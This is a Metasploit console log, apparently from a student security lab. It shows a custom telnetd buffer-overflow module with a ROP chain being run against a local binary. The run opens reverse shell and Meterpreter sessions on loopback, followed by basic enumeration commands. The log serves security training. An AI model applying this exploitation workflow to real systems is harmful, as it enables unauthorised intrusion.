++ -- --=[ 2,738 exploits - 1,384 auxiliary - 2,651 payloads     ]
++ -- --=[ 437 post - 57 encoders - 14 nops - 13 evasion         ]
+
+Metasploit Documentation: https://docs.metasploit.com/
+The Metasploit Framework is a Rapid7 Open Source Project
+
+msf exploit(linux/misc/ssi18_telnetd_bof) > use exploit/linux/misc/ssi18_telnetd_bof
+[*] Using configured payload linux/x86/shell_reverse_tcp
+msf exploit(linux/misc/ssi18_telnetd_bof) > set RHOSTS 127.0.0.1
+RHOSTS => 127.0.0.1
+msf exploit(linux/misc/ssi18_telnetd_bof) > set RPORT 4218
+RPORT => 4218
+msf exploit(linux/misc/ssi18_telnetd_bof) > set PAYLOAD linux/x86/shell_reverse_tcp
+PAYLOAD => linux/x86/shell_reverse_tcp
+msf exploit(linux/misc/ssi18_telnetd_bof) > set LHOST 127.0.0.1
+LHOST => 127.0.0.1
+msf exploit(linux/misc/ssi18_telnetd_bof) > set LPORT 4444
+LPORT => 4444
+msf exploit(linux/misc/ssi18_telnetd_bof) > exploit
+[!] You are binding to a loopback address by setting LHOST to 127.0.0.1. Did you want ReverseListenerBindAddress?
+[*] Started reverse TCP handler on 127.0.0.1:4444
+[*] 127.0.0.1:4218 - Conectando a 127.0.0.1:4218 ...
+[*] 127.0.0.1:4218 - Enviando overflow + cadena ROP (mprotect -> gets@.bss) ...
+[*] 127.0.0.1:4218 - Enviando payload (4096 bytes) a la region RWX en .bss (0x8110000) ...
+[*] 127.0.0.1 - Command shell session 6 closed.
+sessions -l
+^C[*] Exploit completed, but no session was created.
+msf exploit(linux/misc/ssi18_telnetd_bof) > reload_all
+[*] Reloading modules from all module paths...
+/opt/metasploit-framework/embedded/framework/modules/post/linux/gather/enum_protections.rb:188: warning: key "twadmin" is duplicated and overwritten on line 199
+[*] Reloading module...
+
+      .:okOOOkdc'           'cdkOOOko:.
+    .xOOOOOOOOOOOOc       cOOOOOOOOOOOOx.
+   :OOOOOOOOOOOOOOOk,   ,kOOOOOOOOOOOOOOO:
+  'OOOOOOOOOkkkkOOOOO: :OOOOOOOOOOOOOOOOOO'
+  oOOOOOOOO.    .oOOOOoOOOOl.    ,OOOOOOOOo
+  dOOOOOOOO.      .cOOOOOc.      ,OOOOOOOOx
+  lOOOOOOOO.         ;d;         ,OOOOOOOOl
+  .OOOOOOOO.   .;           ;    ,OOOOOOOO.
+   cOOOOOOO.   .OOc.     'oOO.   ,OOOOOOOc
+    oOOOOOO.   .OOOO.   :OOOO.   ,OOOOOOo
+     lOOOOO.   .OOOO.   :OOOO.   ,OOOOOl
+      ;OOOO'   .OOOO.   :OOOO.   ;OOOO;
+       .dOOo   .OOOOocccxOOOO.   xOOd.
+         ,kOl  .OOOOOOOOOOOOO. .dOk,
+           :kk;.OOOOOOOOOOOOO.cOk:
+             ;kOOOOOOOOOOOOOOOk:
+               ,xOOOOOOOOOOOx,
+                 .lOOOOOOOl.
+                    ,dOd,
+                      .
+
+       =[ metasploit v6.5.15-dev-                               ]
++ -- --=[ 2,738 exploits - 1,384 auxiliary - 2,651 payloads     ]
++ -- --=[ 437 post - 57 encoders - 14 nops - 13 evasion         ]
+
+Metasploit Documentation: https://docs.metasploit.com/
+The Metasploit Framework is a Rapid7 Open Source Project
+
+msf exploit(linux/misc/ssi18_telnetd_bof) > use exploit/linux/misc/ssi18_telnetd_bof
+[*] Using configured payload linux/x86/shell_reverse_tcp
+msf exploit(linux/misc/ssi18_telnetd_bof) > set RHOSTS 127.0.0.1
+RHOSTS => 127.0.0.1
+msf exploit(linux/misc/ssi18_telnetd_bof) > set RPORT 4218
+RPORT => 4218
+msf exploit(linux/misc/ssi18_telnetd_bof) > set PAYLOAD linux/x86/shell_reverse_tcp
+PAYLOAD => linux/x86/shell_reverse_tcp
+msf exploit(linux/misc/ssi18_telnetd_bof) > set LHOST 127.0.0.1
+LHOST => 127.0.0.1
+msf exploit(linux/misc/ssi18_telnetd_bof) > set LPORT 4444
+LPORT => 4444
+msf exploit(linux/misc/ssi18_telnetd_bof) > exploit
+[!] You are binding to a loopback address by setting LHOST to 127.0.0.1. Did you want ReverseListenerBindAddress?
+[*] Started reverse TCP handler on 127.0.0.1:4444
+[*] 127.0.0.1:4218 - Conectando a 127.0.0.1:4218 ...
+[*] 127.0.0.1:4218 - Enviando overflow + cadena ROP (mprotect -> gets@.bss) ...
+[*] 127.0.0.1:4218 - Enviando payload (4096 bytes) a la region RWX en .bss (0x8110000) ...
+[*] 127.0.0.1 - Command shell session 7 closed.
+sessions -l
+^C[*] Exploit completed, but no session was created.
+msf exploit(linux/misc/ssi18_telnetd_bof) > set PrependFork true
+PrependFork => true
+msf exploit(linux/misc/ssi18_telnetd_bof) > exploit -z -j
+[*] Exploit running as background job 0.
+[*] Exploit completed, but no session was created.
+
+[!] You are binding to a loopback address by setting LHOST to 127.0.0.1. Did you want ReverseListenerBindAddress?
+[*] Started reverse TCP handler on 127.0.0.1:4444
+msf exploit(linux/misc/ssi18_telnetd_bof) > [*] 127.0.0.1:4218 - Conectando a 127.0.0.1:4218 ...
+[*] 127.0.0.1:4218 - Enviando overflow + cadena ROP (mprotect -> gets@.bss) ...
+[*] 127.0.0.1:4218 - Enviando payload (4096 bytes) a la region RWX en .bss (0x8110000) ...
+[*] Command shell session 8 opened (127.0.0.1:4444 -> 127.0.0.1:50250) at 2026-12-15 21:41:09 +0100
+
+msf exploit(linux/misc/ssi18_telnetd_bof) > sessions -l
+
+Active sessions
+===============
+
+  Id  Name  Type             Information  Connection
+  --  ----  ----             -----------  ----------
+  8         shell x86/linux               127.0.0.1:4444 -> 127.0.0.1:50250 (127.0.0.1)
+
+msf exploit(linux/misc/ssi18_telnetd_bof) > sessions -i 8
+[*] Starting interaction with 8...
+
+id
+uid=1000(jongu) gid=1000(jongu) groups=1000(jongu),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),100(users)
+whoami
+jongu
+uname -a
+Linux JonGuardia 6.18.58.1-microsoft-standard-WSL2 #1 SMP PREEMPT_DYNAMIC Tue Oct 27 00:24:11 UTC 2026 x86_64 GNU/Linux
+^C
+Abort session 8? [y/N]  ^X
+[*] Aborting foreground process in the shell session
+//bin/sh: 6: : not found
+exit
+[*] 127.0.0.1 - Command shell session 8 closed.
+msf exploit(linux/misc/ssi18_telnetd_bof) > set PAYLOAD linux/x86/meterpreter/reverse_tcp
+PAYLOAD => linux/x86/meterpreter/reverse_tcp
+msf exploit(linux/misc/ssi18_telnetd_bof) > set LHOST 127.0.0.1
+LHOST => 127.0.0.1
+msf exploit(linux/misc/ssi18_telnetd_bof) > set LPORT 4444
+LPORT => 4444
+msf exploit(linux/misc/ssi18_telnetd_bof) > set PrependFork true
+PrependFork => true
+msf exploit(linux/misc/ssi18_telnetd_bof) > exploit -z -j
+[*] Exploit running as background job 1.
+[*] Exploit completed, but no session was created.
+
+[!] You are binding to a loopback address by setting LHOST to 127.0.0.1. Did you want ReverseListenerBindAddress?
+[*] Started reverse TCP handler on 127.0.0.1:4444
+msf exploit(linux/misc/ssi18_telnetd_bof) > sessions -l[*] 127.0.0.1:4218 - Conectando a 127.0.0.1:4218 ...
+[*] 127.0.0.1:4218 - Enviando overflow + cadena ROP (mprotect -> gets@.bss) ...
+[*] 127.0.0.1:4218 - Enviando payload (4096 bytes) a la region RWX en .bss (0x8110000) ...
+[*] Sending stage (1079144 bytes) to 127.0.0.1
+[*] Meterpreter session 9 opened (127.0.0.1:4444 -> 127.0.0.1:39518) at 2026-12-15 21:43:42 +0100
+
+
+Active sessions
+===============
+
+  Id  Name  Type                   Information                     Connection
+  --  ----  ----                   -----------                     ----------
+  9         meterpreter x86/linux  jongu @ JonGuardia.localdomain  127.0.0.1:4444 -> 127.0.0.1:39518
+                                                                    (127.0.0.1)
+
+msf exploit(linux/misc/ssi18_telnetd_bof) > sessions -i 9
+[*] Starting interaction with 9...
+
+meterpreter > sysinfo
+Computer     : JonGuardia.localdomain
+OS           : Ubuntu 26.04 (Linux 6.18.58.1-microsoft-standard-WSL2)
+Architecture : x64
+BuildTuple   : i486-linux-musl
+Meterpreter  : x86/linux
+meterpreter > getuid
+Server username: jongu
+meterpreter > shell
+Process 3967 created.
+Channel 1 created.
+id
+uid=1000(jongu) gid=1000(jongu) groups=1000(jongu),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),100(users)
+pwd
+ls
+cat /etc/hostname/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/telnet.4
+etc
+telnetd4.32.bin
+
+JonGuardia
+
+exit
+meterpreter > exit
+[*] Shutting down session: 9
+
+[*] 127.0.0.1 - Meterpreter session 9 closed.  Reason: Died
+msf exploit(linux/misc/ssi18_telnetd_bof) > sessions -k 9
+[*] Killing the following session(s): 9
+[-] Invalid session identifier: 9
+msf exploit(linux/misc/ssi18_telnetd_bof) >
+msf exploit(linux/misc/ssi18_telnetd_bof) > exit
+jongu@JonGuardia:/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/telnet.4$
